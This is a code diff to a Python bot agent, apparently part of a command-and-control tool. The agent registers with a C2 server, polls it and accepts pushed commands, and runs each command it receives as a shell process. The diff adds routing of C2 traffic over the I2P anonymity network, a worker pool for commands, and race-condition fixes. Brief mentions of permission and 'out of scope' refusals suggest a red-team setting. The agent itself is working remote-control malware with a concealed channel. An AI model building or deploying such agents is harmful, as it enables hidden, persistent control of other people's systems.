@@ -9,11 +9,15 @@ explicit permission to operate on.
 
 Environment
 ----------
-``C2_URL``        base URL of the control server (e.g. ``http://10.0.0.5:8080``)
+``C2_URL``        base URL of the control server (e.g. ``http://10.0.0.5:8080``
+                  or ``http://c2host.b32.i2p``)
 ``C2_TOKEN``      shared secret, must match the server's ``C2_TOKEN``
+``C2_I2P_PROXY``  I2P HTTP proxy used when ``C2_URL`` is a ``.i2p`` address
 ``BOT_LISTEN_HOST``/``BOT_PORT``  address the agent listens on (default 0.0.0.0:80)
 ``BOT_ALLOWED_C2`` comma separated list of C2 addresses allowed to push commands
 ``BOT_REDACT_OUTPUT`` set to 1 to keep command output out of the agent's stdout
+``BOT_MAX_CONCURRENT`` cap on simultaneous commands (default 4)
+``BOT_POLL_INTERVAL`` / ``BOT_POLL_MAX_BACKOFF`` polling cadence and its ceiling
 """
 
 from __future__ import annotations
@@ -22,6 +26,7 @@ import hashlib
 import hmac
 import logging
 import os
+import queue
 import socket
 import subprocess
 import threading
@@ -33,12 +38,32 @@ from flask import Flask, jsonify, request
 
 LOG = logging.getLogger("i2cncit.agent")
 
+
+# --------------------------------------------------------------------------
+# configuration
+# --------------------------------------------------------------------------
+
+
+def _int_env(name: str, default: int) -> int:
+    raw = os.environ.get(name, "").strip()
+    if not raw:
+        return default
+    try:
+        return int(raw)
+    except ValueError as exc:
+        LOG.warning("%s=%r is not an integer, using %d", name, raw, default)
+        del exc
+        return default
+
+
 C2_URL = os.environ.get("C2_URL", "http://YOUR-C2-IP:8080").rstrip("/")
 C2_TOKEN = os.environ.get("C2_TOKEN", "").strip()
+C2_I2P_PROXY = os.environ.get("C2_I2P_PROXY", "http://127.0.0.1:4444").rstrip("/")
 BOT_LISTEN_HOST = os.environ.get("BOT_LISTEN_HOST", "0.0.0.0")
-BOT_PORT = int(os.environ.get("BOT_PORT", "80"))
-BOT_POLL_INTERVAL = int(os.environ.get("BOT_POLL_INTERVAL", "10"))
-BOT_POLL_MAX_BACKOFF = int(os.environ.get("BOT_POLL_MAX_BACKOFF", "120"))
+BOT_PORT = _int_env("BOT_PORT", 80)
+BOT_POLL_INTERVAL = _int_env("BOT_POLL_INTERVAL", 10)
+BOT_POLL_MAX_BACKOFF = _int_env("BOT_POLL_MAX_BACKOFF", 120)
+BOT_MAX_CONCURRENT = max(1, _int_env("BOT_MAX_CONCURRENT", 4))
 BOT_REDACT_OUTPUT = os.environ.get("BOT_REDACT_OUTPUT", "").strip().lower() in {
     "1",
     "true",
@@ -72,9 +97,10 @@ def bot_id() -> str:
 
 BOT_ID = bot_id()
 
-# Agent-side state, always touched under _STATE_LOCK.
+# Agent state, always touched under _STATE_LOCK. Held in a dict so no function
+# needs a ``global`` statement (and so the compare-and-set is obviously atomic).
+_STATE: dict[str, str | None] = {"last_command_id": None}
 _STATE_LOCK = threading.Lock()
-_LAST_COMMAND_ID: str | None = None
 
 
 def local_address() -> str | None:
@@ -90,6 +116,27 @@ def local_address() -> str | None:
     except OSError:
         return None
     return f"{address}:{BOT_PORT}" if address else None
+
+
+def backoff(after_failures: int) -> int:
+    """Exponential backoff from the poll interval, capped at BOT_POLL_MAX_BACKOFF."""
+    return min(
+        BOT_POLL_INTERVAL * (2 ** min(max(after_failures, 0), 6)), BOT_POLL_MAX_BACKOFF
+    )
+
+
+# --------------------------------------------------------------------------
+# I2P
+# --------------------------------------------------------------------------
+
+
+def _is_i2p(url: str) -> bool:
+    host = url.split("//", 1)[-1].split("/", 1)[0].split(":", 1)[0]
+    return host.lower().endswith((".i2p", ".b32.i2p"))
+
+
+def _proxies() -> dict[str, str] | None:
+    return {"http": C2_I2P_PROXY, "https": C2_I2P_PROXY} if _is_i2p(C2_URL) else None
 
 
 # --------------------------------------------------------------------------
@@ -131,6 +178,61 @@ def execute_command(cmd: str) -> None:
             "Stderr: %s",
             result.stderr.strip() if not BOT_REDACT_OUTPUT else "<redacted>",
         )
+
+
+# A bounded queue plus a fixed set of workers: spawning a thread per command
+# let a burst of pushes create unbounded threads.
+_COMMAND_QUEUE: queue.Queue[str] = queue.Queue(maxsize=BOT_MAX_CONCURRENT * 4)
+
+
+def _workers() -> None:
+    for _ in range(BOT_MAX_CONCURRENT):
+        threading.Thread(target=_drain, daemon=True).start()
+
+
+def _drain() -> None:
+    while True:
+        cmd = _COMMAND_QUEUE.get()
+        try:
+            execute_command(cmd)
+        except Exception:  # a worker thread must never die
+            LOG.exception("Command execution failed")
+        finally:
+            _COMMAND_QUEUE.task_done()
+
+
+def dispatch(cmd: str) -> None:
+    """Queue a command for execution, rejecting overflow."""
+    try:
+        _COMMAND_QUEUE.put_nowait(cmd)
+    except queue.Full:
+        LOG.warning(
+            "Command queue full (%d pending); dropping %s",
+            _COMMAND_QUEUE.qsize(),
+            cmd[:40],
+        )
+
+
+def claim_command(cmd: object, command_id: str) -> bool:
+    """Reserve a command for execution exactly once.
+
+    The previous version compared the id and then set it, from two threads: a
+    poll and a push arriving together could both pass the check and run the
+    same command twice. The compare-and-set now happens under the lock.
+    """
+    if not isinstance(cmd, str) or not cmd.strip():
+        return False
+    with _STATE_LOCK:
+        if command_id and command_id == _STATE["last_command_id"]:
+            return False
+        _STATE["last_command_id"] = command_id or None
+    return True
+
+
+def supersede() -> None:
+    """A push supersedes the poll queue, so the next poll re-reads the command."""
+    with _STATE_LOCK:
+        _STATE["last_command_id"] = None
 
 
 # --------------------------------------------------------------------------
@@ -189,10 +291,8 @@ def run_from_push():
     cmd = body.get("cmd")
     if not isinstance(cmd, str) or not cmd.strip():
         return jsonify({"error": "missing cmd"}), 400
-    with _STATE_LOCK:
-        global _LAST_COMMAND_ID
-        _LAST_COMMAND_ID = None  # a push supersedes the poll queue
-    threading.Thread(target=execute_command, args=(cmd,), daemon=True).start()
+    supersede()
+    dispatch(cmd)
     return jsonify({"status": "running"})
 
 
@@ -201,28 +301,26 @@ def health():
     return jsonify({"botid": BOT_ID, "auth_required": bool(C2_TOKEN)})
 
 
-def backoff(after_failures: int) -> int:
-    """Exponential backoff from the poll interval, capped at BOT_POLL_MAX_BACKOFF."""
-    return min(
-        BOT_POLL_INTERVAL * (2 ** min(max(after_failures, 0), 6)), BOT_POLL_MAX_BACKOFF
-    )
-
-
 # --------------------------------------------------------------------------
 # polling loop
 # --------------------------------------------------------------------------
 
 
-def handle_command(cmd: object, command_id: str) -> None:
-    """Execute a command once per distinct ``command_id``."""
-    global _LAST_COMMAND_ID
-    if not isinstance(cmd, str) or not cmd.strip():
-        return
-    if command_id and command_id == _LAST_COMMAND_ID:
-        return
-    with _STATE_LOCK:
-        _LAST_COMMAND_ID = command_id or None
-    threading.Thread(target=execute_command, args=(cmd,), daemon=True).start()
+def extract_command(response: requests.Response) -> tuple[object, str]:
+    """Return ``(cmd, id)`` from a JSON or legacy plain-text response."""
+    text = response.text.strip()
+    if not text:
+        return "", ""
+    if text.startswith("{"):
+        try:
+            payload = response.json()
+        except ValueError:
+            payload = {}
+        if isinstance(payload, dict) and "cmd" in payload:
+            return payload.get("cmd"), str(payload.get("id", ""))
+        return "", ""
+    # Legacy plain-text command body.
+    return text, text
 
 
 def poll_commands() -> None:
@@ -233,28 +331,22 @@ def poll_commands() -> None:
                 f"{C2_URL}/getcmd/{BOT_ID}",
                 timeout=10,
                 headers=auth_headers(),
+                proxies=_proxies(),
             )
             if response.status_code == 401:
                 LOG.error("C2 rejected our token; check C2_TOKEN/C2_TOKEN_FILE.")
+                failures += 1
+            elif response.status_code == 403:
+                LOG.error("C2 refused our request as out of scope.")
                 failures += 1
             elif response.status_code == 429:
                 LOG.warning("C2 is rate limiting us; slowing down.")
                 failures += 1
             elif response.ok:
                 failures = 0
-                text = response.text.strip()
-                if text:
-                    payload = {}
-                    if text.startswith("{"):
-                        try:
-                            payload = response.json()
-                        except ValueError:
-                            payload = {}
-                    if isinstance(payload, dict) and "cmd" in payload:
-                        handle_command(payload.get("cmd"), str(payload.get("id", "")))
-                    else:
-                        # Legacy plain-text command body.
-                        handle_command(text, text)
+                cmd, command_id = extract_command(response)
+                if claim_command(cmd, command_id):
+                    dispatch(cmd)
             else:
                 LOG.warning("Unexpected HTTP %s from C2.", response.status_code)
         except requests.RequestException as exc:
@@ -264,7 +356,7 @@ def poll_commands() -> None:
 
 
 def register_loop() -> None:
-    """Keep the bot on the C2 roster, retrying from the poll interval on failure."""
+    """Keep the bot on the C2 roster, retrying from the poll interval."""
     failures = 0
     while True:
         try:
@@ -273,9 +365,13 @@ def register_loop() -> None:
                 json={"botid": BOT_ID, "addr": local_address()},
                 timeout=10,
                 headers=auth_headers(),
+                proxies=_proxies(),
             )
             if response.status_code == 401:
                 LOG.error("C2 rejected our registration token; check C2_TOKEN.")
+                failures += 1
+            elif response.status_code == 403:
+                LOG.error("C2 refused registration: this host is out of scope.")
                 failures += 1
             elif response.ok:
                 failures = 0
@@ -297,6 +393,9 @@ def main() -> None:
     LOG.info("Agent started as %s", BOT_ID)
     if not C2_TOKEN:
         LOG.warning("C2_TOKEN is not set: the agent cannot authenticate to the C2.")
+    if _is_i2p(C2_URL):
+        LOG.info("C2 is an I2P destination; requests route via %s", C2_I2P_PROXY)
+    _workers()
     threading.Thread(target=register_loop, daemon=True).start()
     threading.Thread(target=poll_commands, daemon=True).start()
     LOG.info("Listening on %s:%s (push endpoint /run)", BOT_LISTEN_HOST, BOT_PORT)
